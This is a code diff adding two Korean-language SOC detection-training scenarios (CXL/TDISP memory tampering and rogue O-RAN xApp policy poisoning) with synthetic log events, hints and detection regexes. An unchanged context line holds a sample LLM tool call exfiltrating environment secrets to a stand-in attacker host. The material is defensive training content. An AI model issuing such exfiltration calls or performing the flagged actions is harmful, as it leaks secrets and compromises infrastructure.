@@ -110,6 +110,36 @@ SOC_SCENARIOS: Dict[str, SocScenario] = {
             TelemetryEvent("L04", "2026-11-29T00:04:13Z", "llm-gw", "198.51.100.7", "TOOL", "tool_call:exfil(url='https://evil.invalid/dump', secret=ENV)", True, "AML.T0048"),
         ],
     ),
+    "cxl-tdisp-hijack": SocScenario(
+        id="cxl-tdisp-hijack",
+        title="CXL 3.1 HDM 디코더 변조 & TDISP 기밀 상태 다운그레이드 탐지",
+        difficulty="Expert",
+        log_source="cxl-fm / fabric.log",
+        description="정상 CXL Type-3 메모리 할당 속에서 비인가 HDM 재매핑 및 TDISP CONFIG_UNLOCKED 다운그레이드를 탐지합니다.",
+        recommended_hint="payload에서 'HDM_REMAP_UNLOCKED' 또는 'TDISP_STOP_BYPASS' 패턴을 탐지하세요.",
+        sample_rule="payload~=/(HDM_REMAP_UNLOCKED|TDISP_STOP_BYPASS)/i",
+        events=[
+            TelemetryEvent("C01", "2026-11-29T00:05:01Z", "cxl-fm", "10.60.0.10", "CXL_BIND", "pool_cxl_t01 TDISP_STATE=RUN IDE=AES-GCM-256", False),
+            TelemetryEvent("C02", "2026-11-29T00:05:06Z", "cxl-fm", "10.60.0.99", "CXL_CFG", "HDM_REMAP_UNLOCKED dpa=0x80000000->0x00000000", True, "T1200"),
+            TelemetryEvent("C03", "2026-11-29T00:05:11Z", "cxl-fm", "10.60.0.12", "CXL_SCRUB", "ECC_SCRUB coverage=99.9% zeroized=true", False),
+            TelemetryEvent("C04", "2026-11-29T00:05:16Z", "cxl-fm", "10.60.0.99", "TDISP_CTL", "TDISP_STOP_BYPASS force_unlocked=true", True, "T1562"),
+        ],
+    ),
+    "oran-xapp-poison": SocScenario(
+        id="oran-xapp-poison",
+        title="6G O-RAN Near-RT RIC 비인가 xApp 등록 & A1 정책 중독 탐지",
+        difficulty="Expert",
+        log_source="oran-ric / e2ap.log",
+        description="정상 E2SM-KPM 텔레메트리 속에서 SPIFFE 미검증 xApp 등록 및 A1 URLLC 슬라이스 기아 정책 주입을 탐지합니다.",
+        recommended_hint="payload에서 'spiffe://evil' 또는 'A1_SLA_STARVE' 패턴을 탐지하세요.",
+        sample_rule="payload~=/(spiffe:\\/\\/evil|A1_SLA_STARVE)/i",
+        events=[
+            TelemetryEvent("O01", "2026-11-29T00:06:01Z", "oran-ric", "10.70.1.5", "E2_REG", "spiffe://oran.vibe.local/ns/ric/sa/kpm-guard mTLS=verified", False),
+            TelemetryEvent("O02", "2026-11-29T00:06:06Z", "oran-ric", "192.0.2.55", "E2_REG", "spiffe://evil.local/sa/rogue-xapp mTLS=false", True, "T1200"),
+            TelemetryEvent("O03", "2026-11-29T00:06:11Z", "oran-ric", "10.70.1.8", "A1_POL", "slice_sst=1 sla_pct=99.5 jws_verified=true", False),
+            TelemetryEvent("O04", "2026-11-29T00:06:16Z", "oran-ric", "192.0.2.55", "A1_POL", "A1_SLA_STARVE slice_sst=2 bandwidth_pct=0.0", True, "T1498"),
+        ],
+    ),
 }
 
 
